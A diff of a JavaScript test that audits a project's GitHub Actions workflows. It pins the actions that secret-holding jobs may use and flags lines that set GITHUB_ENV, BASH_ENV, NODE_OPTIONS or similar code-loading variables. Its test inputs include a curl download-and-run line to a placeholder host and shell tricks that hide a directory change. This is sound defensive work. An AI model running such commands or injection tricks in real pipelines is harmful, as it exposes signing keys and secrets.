 		if (shell && !/^(bash|sh)$/.test(shell.value)) faults.push(`${file}:${line(shell.i)}: ${body[shell.i].trim()}: a shell of the step's own, which this check does not read`);
 		const run = key('run');
+		const step = { text: body.slice(start, end).join('\n'), line: line(start), key, code: null };
+		steps.push(step);
 		if (!run) return;
-		const folder = key('working-directory');
-		let cwd = '.';
-		if (folder) {
-			const path = /^(["']?)([\w./-]+)\1$/.exec(folder.value)?.[2];
-			if (!path) return faults.push(`${file}:${line(folder.i)}: ${body[folder.i].trim()}: a working directory this check cannot resolve`);
+		const own = key('working-directory');
+		let cwd = folder;
+		if (own) {
+			const path = /^(["']?)([\w./-]+)\1$/.exec(own.value)?.[2];
+			if (!path) return faults.push(`${file}:${line(own.i)}: ${body[own.i].trim()}: a working directory this check cannot resolve`);
 			cwd = posix.normalize(path);
 		}
 		if (/^\|[-+0-9]*$/.test(run.value)) {
@@ -1019,16 +1226,18 @@ function runScripts(j, file) {
 				lines.push(text);
 			}
 			const indent = Math.min(...lines.filter(text => text.trim()).map(text => /^ */.exec(text)[0].length));
-			sources.push({ file, code: lines.map(text => text.slice(indent)).join('\n'), cwd, line: line(run.i + 1) });
+			step.code = lines.map(text => text.slice(indent)).join('\n');
+			sources.push({ file, code: step.code, cwd, line: line(run.i + 1) });
 			return;
 		}
 		const next = body.slice(run.i + 1, end).find(text => text.trim() && !/^\s*#/.test(text));
 		if (/^[>"']/.test(run.value) || (next && /^ */.exec(next)[0].length > 8)) {
 			return faults.push(`${file}:${line(run.i)}: ${body[run.i].trim()}: a run: written another way than one plain line or a block (|), which this check does not read`);
 		}
+		step.code = run.value;
 		sources.push({ file, code: run.value, cwd, line: line(run.i) });
 	});
-	return { sources, faults };
+	return { sources, faults, steps };
 }
 
 /** What the release checks read: the workflow's text, its jobs, those that hold the keys, and the scripts of the
@@ -1054,11 +1263,224 @@ function followKeyHolders({ text, release, holdsKeys, readScript }) {
 }
 
 // ---------------------------------------------------------------------------------------------------------------------
-// The floor: main's test as it was before #1118 (origin/main at 26950dc7), kept whole so that this test is never weaker
-// than it. Its regular expressions over a job's whole text and over the whole text of the scripts it finds still run, on
-// the real files and on every planted fault, beside the structured reading above: a change either refuses fails. The
-// only changes: a comment at column 0 no longer ends a job (#1118), and release.yml and the scripts are read from the
-// context, so that planted faults reach it. Never weaken it to make it agree with the reading above.
+// What a job that holds a key may load besides its own steps (#1136): the actions it uses, and nothing that makes a
+// later step, a shell or node load code of its own choosing.
+
+/** The actions each job that holds a key uses, in every workflow, by name and pinned commit exactly as the workflow has
+ * them (the version is the comment beside each there). A job that holds a key is one the workflow gives a secret or an
+ * environment, as the release checks decide it. An action added to such a job, or pinned to another commit, fails until
+ * it is added here in the same change, where a reviewer sees it; so does a job that comes to hold a key. Each entry must
+ * be used, so that the list stays what the jobs run. */
+const KEY_HOLDER_ACTIONS = {
+	'ci.yml': {
+		changes: ['actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1'],
+	},
+	'relay.yml': {
+		development: ['actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1', 'actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1'],
+		production: ['actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1', 'actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1'],
+	},
+	'release.yml': {
+		release: [
+			'actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1',
+			'actions/setup-node@949feb2413d6458794dcd2491c4babbbce0c15c1',
+			'actions/upload-artifact@cf430e030ddbb5b0abf93d22962f4752f3646cd9',
+		],
+	},
+};
+
+/** Names a job that holds a key may not set or write, in its text, the workflow's text outside its jobs, or any script
+ * it runs, each with the pattern that finds it on a line of code (whole-line comments are no code). A file the runner
+ * reads between steps (`GITHUB_ENV`, `GITHUB_PATH`, or their folder by its name), and the variables that make a shell
+ * or node load a file first (`BASH_ENV`, `ENV`, `NODE_OPTIONS`). Each long name is matched as a word wherever it
+ * stands, read or written, which no real file does. `ENV` is a short word, matched only where it is set: as a key
+ * (`ENV:` in YAML or a JavaScript object, quoted or not, not `${ENV:-x}`), an assignment word (`ENV=`, `env ENV=x`,
+ * `export ENV=x`), a property set (`.ENV =`, `["ENV"] =`), named by `export`, `declare`, `typeset`, `readonly`, `local`,
+ * `read`, `printf -v` or `for`, or by `${ENV=x}` and `${ENV:=x}`. Not as part of a longer name (`ENVIRONMENT`), nor where
+ * it is only read (`$ENV`). */
+const LOADS_CODE = [
+	['GITHUB_ENV', /\bGITHUB_ENV\b/],
+	['GITHUB_PATH', /\bGITHUB_PATH\b/],
+	['the folder GITHUB_ENV and GITHUB_PATH are in', /_runner_file_commands\b/],
+	['BASH_ENV', /\bBASH_ENV\b/],
+	['NODE_OPTIONS', /\bNODE_OPTIONS\b/],
+	[
+		'ENV',
+		new RegExp([
+			/(?<![\w$.-])(?<!\$\{)(["'`]?)ENV\1\s*:(?![:=?+-])/.source,
+			/(?<![\w$.-])ENV\+?=(?!=)/.source,
+			/\.ENV\s*=(?!=)|\[\s*(["'`])ENV\2\s*\]\s*=(?!=)/.source,
+			/\b(?:export|declare|typeset|readonly|local|read|printf\s+-v|for)\b[^\n;&|#]*?(?<![\w$.-])ENV\b/.source,
+			/\$\{ENV:?=/.source,
+		].join('|')),
+	],
+];
+
+/** Each line of `text` that sets or writes one of LOADS_CODE's names, as `where:line: text: name`. */
+function loadsCode(text, where, first = 1, slashes = false) {
+	const found = [];
+	const comments = commentLines(text, slashes);
+	text.split('\n').forEach((line, i) => {
+		if (comments[i]) return;
+		for (const [name, pattern] of LOADS_CODE) {
+			if (pattern.test(line)) found.push(`${where}:${first + i}: ${line.trim().slice(0, 120)}: sets or writes ${name}, which would load code of its own into a later step`);
+		}
+	});
+	return found;
+}
+
+/** Scripts a job that holds a key runs in a way `follow` cannot, each by the one command that runs it, the file of the
+ * checkout it is a copy of, which is followed in its place, and why. The command must be run once, from inside `step`,
+ * the whole step that writes the copy and runs it: each of its lines that is not blank or a comment, without its
+ * indentation, in this order and nothing else, its `env:` and its whole script included, which must be in the workflow
+ * exactly once. So any change to that step fails the test until the copy of it here is changed in the same change, where
+ * a reviewer reads it: a function or a variable set before the lines that write the copy changes what they do. Every
+ * other line of the workflow, or of a script its job runs, that names the copy (`names`) is refused, so that nothing
+ * else writes it: following `copy` in its place then holds what runs (#1136). */
+const KEY_HOLDER_COPIES = [
+	{
+		workflow: 'ci.yml',
+		command: 'bash "$RUNNER_TEMP/ci-runner-free" "$RUNNER_LABEL" "$APP_NEEDED" "$ENGINE_NEEDED" <"$answer"',
+		copy: 'scripts/ci-runner-free',
+		step: [
+			'- id: runner',
+			'env:',
+			'RUNNER_LABEL: ${{ vars.CI_MAC_RUNNER }}',
+			'APP_NEEDED: ${{ steps.files.outputs.app }}',
+			'ENGINE_NEEDED: ${{ steps.files.outputs.engine }}',
+			'run: |',
+			'word=',
+			'answer="$RUNNER_TEMP/ci-runners.json"',
+			'if [[ -f $answer ]]; then',
+			"if [[ $(git cat-file -t 'HEAD^1:scripts/ci-runner-free' 2>/dev/null) != blob ]]; then",
+			'echo "The commit this one is merged on has no scripts/ci-runner-free: every macOS job on GitHub\'s runners."',
+			"elif git cat-file blob 'HEAD^1:scripts/ci-runner-free' >\"$RUNNER_TEMP/ci-runner-free\"; then",
+			'word=$(bash "$RUNNER_TEMP/ci-runner-free" "$RUNNER_LABEL" "$APP_NEEDED" "$ENGINE_NEEDED" <"$answer") || word=',
+			'fi',
+			'fi',
+			'rm -f "$answer" "$RUNNER_TEMP/ci-runner-free"',
+			'case $word in',
+			'app | engine) ;;',
+			'*)',
+			'[[ -z $word ]] || echo "The answer was \'$word\', which is no job\'s name: every macOS job on GitHub\'s runners."',
+			'word=',
+			';;',
+			'esac',
+			'printf \'runner=%s\\n\' "$word" >>"$GITHUB_OUTPUT"',
+		],
+		names: /(?<![\w/.-])ci-runner-free\b|RUNNER_TEMP[}"']*\/+ci-runner-free/,
+		why: "main's own scripts/ci-runner-free, written out of git's objects of the commit this one is merged on",
+	},
+];
+
+/** Where `step` stands in `text`, as the numbers of its first and last lines: its lines, each without its indentation,
+ * one after the other once blank lines and comments are left out, starting a step (`      - `) and followed by nothing
+ * deeper than a step's dash. Every place, so that the caller can ask for exactly one. */
+const stepAt = (text, step) => {
+	const lines = text.split('\n').flatMap((line, i) => (line.trim() === '' || /^\s*#/.test(line) ? [] : [{ line, trimmed: line.trim(), number: i + 1 }]));
+	return lines.flatMap((first, i) => {
+		if (!/^ {6}- /.test(first.line) || !step.every((line, k) => lines[i + k]?.trimmed === line)) return [];
+		const after = lines[i + step.length];
+		if (after && /^ */.exec(after.line)[0].length > 6) return [];
+		return [[first.number, lines[i + step.length - 1].number]];
+	});
+};
+
+/** What the jobs of `workflow` that hold a key load besides their own steps, each naming its line: an action not on
+ * KEY_HOLDER_ACTIONS (or an entry no longer used, or a job that holds a key with no entry), and a line of the job, of the
+ * workflow outside its jobs, or of a script the job runs that sets or writes a name of LOADS_CODE. `unfollowed` are the
+ * scripts that could not be followed, as `follow` says; release.yml's other checks fail on those already. */
+function loadedBesideSteps(workflow, text, readScript) {
+	const faults = [];
+	const unfollowed = [];
+	const file = `.github/workflows/${workflow}`;
+	const all = jobs(text);
+	const holders = [...all].filter(([, j]) => j.secrets || j.environment);
+	const listed = KEY_HOLDER_ACTIONS[workflow] ?? {};
+	for (const name of Object.keys(listed)) {
+		if (!holders.some(([other]) => other === name)) faults.push(`${file}: the job ${name} is on KEY_HOLDER_ACTIONS but holds no key (or is gone): take it off`);
+	}
+	// A secret given to the whole workflow, by its own `env:` or anything else outside its jobs, reaches every job, which
+	// a job's own lines do not show: refused outright in every workflow, as release.yml's checks refuse it there, rather
+	// than counting every job as holding a key, which no real workflow needs (#1136).
+	const { around } = readJobs(text);
+	if (namesSecrets(around)) faults.push(`${file}: the workflow names a secret outside its jobs, which gives it to every job: give it in the env: of the one step that needs it`);
+	if (!holders.length) return { faults, unfollowed };
+	// The workflow's own `env:` and `defaults:` reach every job, wherever they stand. Its `defaults:` could give every
+	// step another folder or shell than the one followed here: refused where a job holds a key, as release.yml's are.
+	faults.push(...loadsCode(around, file));
+	around.split('\n').forEach((line, i) => {
+		if (/^defaults:/.test(line)) faults.push(`${file}:${i + 1}: ${line.trim()}: the workflow's own defaults, which this check does not read: give the job its defaults: (defaults:, run:, working-directory:) or the step its working-directory:`);
+	});
+	const copies = KEY_HOLDER_COPIES.filter(c => c.workflow === workflow);
+	const copied = new Map(copies.map(c => [c, 0]));
+	const blocks = new Map(copies.map(c => [c, stepAt(text, c.step)]));
+	for (const c of copies) {
+		const at = blocks.get(c);
+		if (at.length !== 1) faults.push(`${file}: the step excepted for ${c.why}, which writes the copy and runs it, is there ${at.length} times as KEY_HOLDER_COPIES holds it, not once: any change to that step must change its copy in KEY_HOLDER_COPIES in the same change, where a reviewer reads it`);
+		text.split('\n').forEach((line, i) => {
+			if (/^\s*#/.test(line) || !c.names.test(line) || at.some(([from, to]) => i + 1 >= from && i + 1 <= to)) return;
+			faults.push(`${file}:${i + 1}: ${line.trim()}: names the copy excepted for ${c.why} outside the step that writes and runs it: leave it to that step`);
+		});
+	}
+	for (const [name, j] of holders) {
+		const actions = listed[name];
+		if (!actions) faults.push(`${file}: the job ${name} holds a key but has no list of its actions on KEY_HOLDER_ACTIONS: add the job with the actions it uses`);
+		const used = new Set();
+		j.body.forEach((line, i) => {
+			if (/^\s*#/.test(line)) return;
+			const ref = USES.exec(line)?.[1];
+			if (!ref) return;
+			used.add(ref);
+			if (actions && !actions.includes(ref)) faults.push(`${file}:${j.first + i}: ${ref}: an action the job ${name}, which holds a key, does not have on KEY_HOLDER_ACTIONS: add it there, by name and commit, in the same change`);
+		});
+		for (const ref of actions ?? []) if (!used.has(ref)) faults.push(`${file}: ${ref} is on KEY_HOLDER_ACTIONS for the job ${name}, which no longer uses it: take it off`);
+		faults.push(...loadsCode(j.body.join('\n'), file, j.first));
+		const read = runScripts(j, file, { readDefaults: workflow !== 'release.yml' });
+		const followed = follow(read.sources, readScript);
+		unfollowed.push(...read.faults);
+		const scripts = new Map(followed.scripts);
+		for (const fault of followed.faults) {
+			// The excepted command, run from inside its block, which must be there once.
+			const c = copies.find(c => fault.includes(`: ${c.command}: `) && blocks.get(c).some(([from, to]) => {
+				const line = Number(/^[^:]+:(\d+):/.exec(fault)?.[1]);
+				return line >= from && line <= to;
+			}));
+			if (!c) {
+				unfollowed.push(fault);
+				continue;
+			}
+			copied.set(c, copied.get(c) + 1);
+			const more = follow([{ file, code: `bash ${c.copy}`, cwd: '.', line: 1 }], readScript);
+			unfollowed.push(...more.faults);
+			for (const [path, script] of more.scripts) scripts.set(path, script);
+		}
+		for (const [path, { text: script, type }] of scripts) {
+			const slashes = type === 'module' || type === 'swift';
+			faults.push(...loadsCode(script, path, 1, slashes));
+			// Nor does a script the job runs write the copy, the copy itself aside.
+			const comments = commentLines(script, slashes);
+			for (const c of copies) {
+				if (path === c.copy) continue;
+				script.split('\n').forEach((line, i) => {
+					if (!comments[i] && c.names.test(line)) faults.push(`${path}:${i + 1}: ${line.trim()}: names the copy excepted for ${c.why}: leave it to the step of ${file} that writes and runs it`);
+				});
+			}
+		}
+	}
+	for (const [c, times] of copied) {
+		if (times !== 1) faults.push(`${file}: the command excepted for ${c.why} is run ${times} times from its step, not once: read the change, then update KEY_HOLDER_COPIES`);
+	}
+	return { faults, unfollowed };
+}
+
+// ---------------------------------------------------------------------------------------------------------------------
+// The floor: main's test as it was before #1118 (origin/main at 26950dc7), every check it made of the files kept, so
+// that this test is never weaker than it. Its regular expressions over a job's whole text and over the whole text of the
+// scripts it finds still run, on the real files and on every planted fault, beside the structured reading above: a
+// change either refuses fails. The only changes: a comment at column 0 no longer ends a job (#1118), and release.yml and
+// the scripts are read from the context, so that planted faults reach it. Left out: its four unit tests on fixed strings
+// (readPermissions, jobs, namesSecrets, withScripts), which read no file, and whose cases the unit tests above of the
+// same functions here hold too. Never weaken it to make it agree with the reading above.
 
 const FLOOR = (() => {
 	let releaseText;
@@ -1383,20 +1805,25 @@ const FLOOR = (() => {
 		for (const script of ['app/build.sh', 'app/release.sh', 'app/remote-helper.sh', 'app/check-release-build.mts', 'app/release-notes.mjs']) {
 			assert.ok(ran.has(script), `${script} runs where the keys are, but following the scripts did not find it`);
 		}
-		for (const script of ran) assert.deepEqual(withScripts(codeOf(readOrThrow(script))), [], script);
+		for (const script of ran) assert.deepEqual(withScripts(codeOf(readOrThrow(script), script)), [], script);
 	});
 
-	/** A script's text without its whole-line comments (`#`, `//`, ` * `), which run nothing. */
-	const codeOf = text => text.split('\n').filter(line => !/^\s*(#|\/\/|\/?\*)/.test(line)).join('\n');
+	/** A script's text without its whole-line comments, which run nothing. #1136: by the file's kind, so that a shell
+	 * line starting `//` (`//usr/bin/env npm install`) is read as the command it is; this drops only lines main's rule
+	 * dropped, so the floor is only made stricter (commentLines). */
+	const codeOf = (text, path) => {
+		const comments = commentLines(text, SLASH_COMMENTS.test(path));
+		return text.split('\n').filter((_, i) => !comments[i]).join('\n');
+	};
 
 	/** Every script of the repository that `code` runs (`./x.sh`, `node x.mjs`, `swift x.swift`, `bash x`), and every one
 	 * those run in turn, as paths from the top of the checkout. A name is looked for from the top and from app/, where the
 	 * release job's steps and build.sh run. */
 	function scriptsRun(code) {
 		const found = new Set();
-		const queue = [code];
+		const queue = [[code, 'the jobs']];
 		while (queue.length) {
-			const text = codeOf(queue.shift());
+			const text = codeOf(...queue.shift());
 			for (const [, name] of text.matchAll(/(?:^|[\s;&|("'])(?:\.\/|(?:node|swift|bash|zsh|sh)\s+"?)([\w./-]+\.(?:sh|mjs|mts|js|ts|swift))\b/gm)) {
 				for (const path of [name.replace(/^\.\//, ''), `app/${name.replace(/^\.\//, '')}`]) {
 					if (found.has(path)) break;
@@ -1407,7 +1834,7 @@ const FLOOR = (() => {
 						continue;
 					}
 					found.add(path);
-					queue.push(text);
+					queue.push([text, path]);
 					break;
 				}
 			}
@@ -1518,7 +1945,7 @@ test('a job runs to the next job\'s key, whatever the indentation of the comment
 
 test('a workflow whose shape the reader cannot follow is refused, naming the line', () => {
 	const base = ['on: push', 'jobs:', '  a:', '    runs-on: x', '    steps:', '      - run: true'];
-	for (const [what, lines, line] of [
+	const shapes = [
 		['a tab', [...base, '\t    environment: release'], 7],
 		['a tab after spaces', [...base.slice(0, 4), '  \t  environment: release', ...base.slice(4)], 5],
 		['a second document', [...base, '---', 'jobs:'], 7],
@@ -1560,10 +1987,23 @@ test('a workflow whose shape the reader cannot follow is refused, naming the lin
 		['U+2028', ['on: push', 'jobs:', '  a:', '    runs-on: x\u2028    environment: release', '    steps:', '      - run: true'], 4],
 		['U+0085', ['on: push', 'jobs:', '  a:', '    runs-on: x\u0085    environment: release', '    steps:', '      - run: true'], 4],
 		['a reusable workflow', [...base, '  b:', '    uses: ./.github/workflows/x.yml'], 8],
-	]) {
+		// #1136: ordinary YAML the reader refuses, each with the shape to write instead.
+		['with: as a flow mapping', [...base, '        with: { node-version: 26 }'], 7, /a flow mapping .*; write it as a block, one `key: value` per line/],
+		['concurrency as a flow mapping', ['on: push', 'concurrency: { group: x }', ...base.slice(1)], 2, /a flow mapping .*; write it as a block/],
+		['a matrix item as a flow mapping', [...base.slice(0, 4), '    strategy:', '      matrix:', '        include:', '          - { os: macos-26 }', ...base.slice(4)], 8, /a list item written as a flow mapping \(- \{ … \}\), which this reader does not follow; write it as `- key: value`/],
+		['an if: carried onto a second line', [...base.slice(0, 4), "    if: github.ref == 'refs/heads/main' &&", '      github.actor == github.repository_owner', ...base.slice(4)], 6, /a value carried on from the line above; .*as a block: `key: >-`/],
+	];
+	for (const [what, lines, line, why] of shapes) {
 		assert.throws(() => jobs(lines.join('\n')), new RegExp(`line ${line}:`), what);
+		if (why) assert.match(readJobs(lines.join('\n')).faults.find(fault => fault.startsWith(`line ${line}:`)), why, what);
 	}
+	// And what to write instead is read (#1136).
+	assert.doesNotThrow(() => jobs([...base.slice(0, 4), '    if: >-', "      github.ref == 'refs/heads/main' &&", '      github.actor == github.repository_owner', '    strategy:', '      matrix:', '        include:', '          - os: macos-26', '            xcode: x', ...base.slice(4), '        with:', '          node-version: 26'].join('\n')));
 	assert.throws(() => jobs('on: push\n'), /no jobs/);
+	// Each refusal ends with the shape to write instead (#1136).
+	for (const [, lines] of shapes) {
+		for (const fault of readJobs(lines.join('\n')).faults) assert.match(fault, /; (?:write|give|use|put|indent|save|add|quote|close) [^;]+$/, fault);
+	}
 	// What is not structure: a comment, however it ends, and a `#` inside a quoted value or not after a space.
 	const commented = jobs([
 		...base.slice(0, 4), '# note: |', '    name: "a # b: |"', '    environment: release # why: |', '    timeout-minutes: 5#x', ...base.slice(4),
@@ -1619,6 +2059,53 @@ test('every way a script is run is followed (#1118)', () => {
 		assert.equal(faults.length, 1, `${code}: ${faults.join('; ')}`);
 		assert.match(faults[0], new RegExp(`^${line}: .*cannot resolve`), code);
 	}
+	// After a cd the shell is elsewhere, and a relative `$0` names another file (#1136). Only `${0:A:h}`, absolute once
+	// expanded, may be taken into a variable before the cd and used after it.
+	for (const [script, lines, shebang] of [
+		['app/sub/kept.sh', ['D="${0:A:h}"', 'cd /tmp', 'node "$D/../extra.mjs"'], '#!/bin/zsh'],
+		['app/sub/own.sh', ['node "$(dirname "$0")/../extra.mjs"', 'cd "$(dirname "$0")"'], '#!/bin/bash'],
+		['app/sub/sub.sh', ['X="$(cd "$(dirname "$0")" && pwd)"', 'node "$(dirname "$0")/../extra.mjs"'], '#!/bin/bash'],
+		['app/sub/traps.sh', ['W="$(mktemp -d)"', 'trap \'rm -rf "$W"\' EXIT', "trap 'exit 129' HUP", "trap 'exit 130' INT", "trap 'exit 143' TERM", 'node "${0:A:h}/../extra.mjs"'], '#!/bin/zsh'],
+	]) {
+		files[script] = `${shebang}\n${lines.join('\n')}\n`;
+		assert.deepEqual(found(`./sub/${script.split('/').pop()}`).filter(path => path !== script), ['app/extra.mjs', 'app/more.mjs'], lines.join('; '));
+	}
+	for (const [lines, shebang] of [
+		[['cd ..', 'node "$(dirname "$0")/extra.mjs"'], '#!/bin/bash'],
+		[['cd ..', 'node "${0%/*}/extra.mjs"'], '#!/bin/bash'],
+		[['pushd /tmp', 'node "${0:A:h}/extra.mjs"'], '#!/bin/zsh'],
+		[['D="$(dirname "$0")"', 'cd /tmp', 'node "$D/extra.mjs"'], '#!/bin/bash'],
+		[['cd /tmp', 'D="${0:A:h}"', 'node "$D/extra.mjs"'], '#!/bin/zsh'],
+		[['cd "$(dirname "$0")"', 'cd "$(dirname "$0")"'], '#!/bin/bash'],
+		[['run() { node "$(dirname "$0")/extra.mjs"; }', 'cd /tmp', 'run'], '#!/bin/bash'],
+		[['function run {', '  node "${0:A:h}/extra.mjs"', '}', 'cd /tmp', 'run'], '#!/bin/zsh'],
+		[['D="$(dirname "$0")"', 'trap \'node "$D/extra.mjs"\' EXIT', 'cd /tmp'], '#!/bin/bash'],
+		[['cd /tmp', '. "${0:A:h}/sourced.sh"'], '#!/bin/zsh'],
+		// The second read of #1136: a cd however the shell is given it, and a script read in, which can run one.
+		[['"cd" /tmp', 'node "$(dirname "$0")/extra.mjs"'], '#!/bin/bash'], [["'cd' /tmp", 'node "${0:A:h}/extra.mjs"'], '#!/bin/zsh'],
+		[['\\cd /tmp', 'node "${0%/*}/extra.mjs"'], '#!/bin/bash'], [['command cd /tmp', 'node "${0%/*}/extra.mjs"'], '#!/bin/bash'],
+		[['GO=cd', '$GO /tmp', 'node "${0%/*}/extra.mjs"'], '#!/bin/bash'], [['. ./lib.sh', 'node "$(dirname "$0")/extra.mjs"'], '#!/bin/bash'],
+		[['source lib.sh', 'node "${0:A:h}/extra.mjs"'], '#!/bin/zsh'], [['builtin . ./lib.sh', 'node "${0%/*}/extra.mjs"'], '#!/bin/bash'],
+		[["trap 'cd /tmp' DEBUG", 'node "${0%/*}/extra.mjs"'], '#!/bin/bash'], [['trap "c""d /tmp" DEBUG', 'node "${0%/*}/extra.mjs"'], '#!/bin/bash'],
+		[["trap -- '. ./lib.sh' DEBUG", 'node "${0:A:h}/extra.mjs"'], '#!/bin/zsh'],
+	]) {
+		files['app/lib.sh'] = 'true\n';
+		files['app/moved.sh'] = `${shebang}\n${lines.join('\n')}\n`;
+		const faults = follow([{ file: 'x', code: './moved.sh', cwd: 'app', line: 1 }], path => files[path] ?? null).faults;
+		assert.equal(faults.length, 1, `${lines.join('; ')}: ${faults.join('; ')}`);
+		assert.match(faults[0], /^app\/moved\.sh:\d+: .*the script's own folder from \$0 after a cd/, lines.join('; '));
+	}
+	// Inside single quotes the shell keeps a form as typed: the path is that text, never the script's folder (#1136).
+	for (const [line, shebang] of [["node '${0:A:h}/extra.mjs'", '#!/bin/zsh'], ['node \'$(dirname "$0")/extra.mjs\'', '#!/bin/bash'], ["node '${0%/*}'/extra.mjs", '#!/bin/bash']]) {
+		files['app/quoted.sh'] = `${shebang}\n${line}\n`;
+		const faults = follow([{ file: 'x', code: './quoted.sh', cwd: 'app', line: 1 }], path => files[path] ?? null).faults;
+		assert.equal(faults.length, 1, `${line}: ${faults.join('; ')}`);
+		assert.match(faults[0], /^app\/quoted\.sh:2: .*which is no file of the checkout/, line);
+	}
+	// A script sourced after a cd keeps its caller's `$0`, which no longer names the caller's file from there.
+	files['app/sourced.sh'] = 'node "$(dirname "$0")/extra.mjs"\n';
+	files['app/moved.sh'] = '#!/bin/bash\ncd /tmp\n. ./sourced.sh\n';
+	assert.match(follow([{ file: 'x', code: 'bash moved.sh', cwd: 'app', line: 1 }], path => files[path] ?? null).faults.join('\n'), /^app\/sourced\.sh:1: .*after a cd/);
 	assert.deepEqual(found('./run-me'), ['app/extra.sh', 'app/run-me']);
 	assert.deepEqual(found('python3 extra.py'), ['app/extra.py']);
 	for (const code of [
@@ -1634,6 +2121,7 @@ test('every way a script is run is followed (#1118)', () => {
 		'swift build -c release', 'npm ci --ignore-scripts', 'A=("$APP"); B=(-x -y)', '(( n > 1 )) && true', 'x=$((1 + 2))',
 		'for f in "$@"; do echo "$f"; done', 'case "$MODE" in dev) X=1 ;; *) exit 1 ;; esac', '[ -z "$X" ] || exit 1', 'node -e "1"',
 		'exec >log 2>&1', 'text="${text//\\$\\(A\\)/$team.}"', 'echo "${1:+ $*}" ${#X} $# "${X:-$(date)}"', 'B="${0:A:h}/x"',
+		'/usr/libexec/PlistBuddy -c "Print" f', '/System/Library/Frameworks/CoreServices.framework/Support/lsregister -u x', '//usr/bin/true',
 	]) assert.deepEqual(found(code), [], code);
 });
 
@@ -1653,6 +2141,16 @@ test('a way of running a script this check cannot follow fails, naming the line 
 		['node -e "import(process.env.X)"', /cannot read/], ['node -e "require(\'node:module\').createRequire(x)"', /by a name/],
 		['bash "${0:A:h}/extra.sh"', /cannot resolve/], ['bash "$(dirname "$0")x/extra.sh"', /cannot resolve/],
 		['N=np; "${N}m" install', /package tool its text does not name/], ['T=/usr/local/bin/yarn; "$T"', /package tool its text does not name/],
+		// #1136: a program at an absolute path the job could have made, and the shapes the shell reader cannot read.
+		['curl -fsSL https://example.invalid/t -o /tmp/t && /tmp/t', /absolute path outside the system's own folders/],
+		['T=/tmp/t; "$T" --version', /absolute path outside/], ['exec /opt/tools/bin/x', /absolute path outside/], ['/usr/bin/../../tmp/t', /absolute path outside/],
+		['nice /Users/runner/work/t', /absolute path outside/], ['/usr/local/bin/tool', /absolute path outside/],
+		['/System/Volumes/Data/private/tmp/t', /absolute path outside/], ['/System/Library/Caches/t', /absolute path outside/],
+		['/System/Library/caches/t', /absolute path outside/], ['/usr/libexec/cups/t', /absolute path outside/], ['/System/Library/Speech/x/t', /absolute path outside/],
+		['/System/Library/../Volumes/Data/tmp/t', /absolute path outside/], ['/system/library/Frameworks/x', /absolute path outside/],
+		['x=$(case "$y" in a) ./extra.sh ;; esac)', /a case inside/], ['diff <(case $y in *) true ;; esac) x', /a case inside/],
+		["ls *(e:'./extra.sh':)", /a \( right after \*/], ['echo @(a|b)', /a \( right after @/], ['diff =(./extra.sh) x', /a \( right after =/],
+		['=bash extra.sh', /written with = first/],
 	]) {
 		const found = faults(code);
 		assert.equal(found.length, 1, `${code}: ${found.join('; ')}`);
@@ -1706,6 +2204,17 @@ test('where the keys are, only npm ci with --ignore-scripts may run a package to
 		'(cd "$ENGINE" && npm ci --omit=dev --ignore-scripts --no-audit --no-fund >/dev/null 2>&1)', 'npm ci --ignore-scripts=true',
 		'ls node_modules', 'echo npm-shrinkwrap.json', 'cat .npmrc', 'package-manager-cache: false', 'mynpm ci',
 	]) assert.deepEqual(withScripts(allowed), [], allowed);
+});
+
+test('a comment is a comment by the file\'s kind: # in shell, // and /* */ in JavaScript and Swift (#1136)', () => {
+	const kept = (text, slashes) => codeOf(text, slashes).split('\n').filter(Boolean);
+	assert.deepEqual(kept('# a\n  # b\n//usr/bin/env npm install\n/* x */\n * y\nrun', false), ['//usr/bin/env npm install', '/* x */', ' * y', 'run']);
+	assert.deepEqual(kept('#!/usr/bin/env node\n// a\n/**\n * b\n npm\n */\n/* c */\n/* d */ e()\nx = 1\n\t* f()\n#g', true), [' npm', '/* d */ e()', 'x = 1', '\t* f()', '#g']);
+	// Never more lines than the rule before #1136 took for comments: a reading that used it is never weakened.
+	const before = text => text.split('\n').filter(line => !/^\s*(#|\/\/|\/?\*)/.test(line));
+	for (const text of ['# a\n//b\n/*c\nd\n*/\n* e', '/* a */ b\n *c\n#!x\n#y', '/*\nnpm\n*/']) {
+		for (const slashes of [true, false]) for (const line of before(text)) assert.ok(kept(text, slashes).includes(line) || line === '', `${slashes}: ${line}`);
+	}
 });
 
 // ---------------------------------------------------------------------------------------------------------------------
@@ -1836,24 +2345,39 @@ const RELEASE_CHECKS = {
 		for (const name of holdsKeys) {
 			const found = steps(release.get(name));
 			const at = pattern => found.findIndex(step => pattern.test(step));
-			const removal = at(/security delete-keychain "\$RUNNER_TEMP\/signing\.keychain-db"/);
-			assert.ok(removal >= 0, `${name} never removes the signing keychain`);
+			// The removal's commands, as the shell runs them: not text of a here-document, a comment or a function (#1136).
+			const read = runScripts(release.get(name), '.github/workflows/release.yml').steps;
+			assert.equal(read.length, found.length, 'the steps are not read alike');
+			const commandsIn = code => {
+				if (code === null) return [];
+				let units;
+				try {
+					units = readShell(code);
+				} catch {
+					return [];
+				}
+				const bodies = functionBodies(units);
+				return commandsOf(units[0].tokens).filter(c => !bodies.some(([from, to]) => c.at >= from && c.at <= to)).map(c => c.words.map(w => w.text));
+			};
+			const removal = read.findIndex(step => commandsIn(step.code).some(words => words.join(' ') === 'security delete-keychain "$RUNNER_TEMP/signing.keychain-db"'));
+			assert.ok(removal >= 0, `${name} never removes the signing keychain (by the command security delete-keychain "$RUNNER_TEMP/signing.keychain-db" in a step's own script)`);
+			const commands = commandsIn(read[removal].code);
 			// As the step's own key, on its own line: not a line of its script.
 			assert.match(found[removal], /^(?: {6}- | {8})if:\s*always\(\)\s*$/im, 'the keys must go whatever failed before');
 			// Every file the job decoded into RUNNER_TEMP, by one `rm -f`, which tries each whatever happens to the others:
 			// the notary key, pi² Remote's profile (#1105) and the certificate, which stays there if its import failed
 			// (#1118). The step runs under bash -e, so a second `rm` would not run once the first had failed.
-			const removed = [...found[removal].matchAll(/^\s+rm -f ([^\n]*)$/gm)];
+			const removed = commands.filter(words => words[0] === 'rm' && words[1] === '-f');
 			for (const file of ['notary.p8', 'pi2-remote.provisionprofile', 'developer-id.p12']) {
-				const by = removed.filter(([, files]) => files.includes(`"$RUNNER_TEMP/${file}"`));
+				const by = removed.filter(words => words.includes(`"$RUNNER_TEMP/${file}"`));
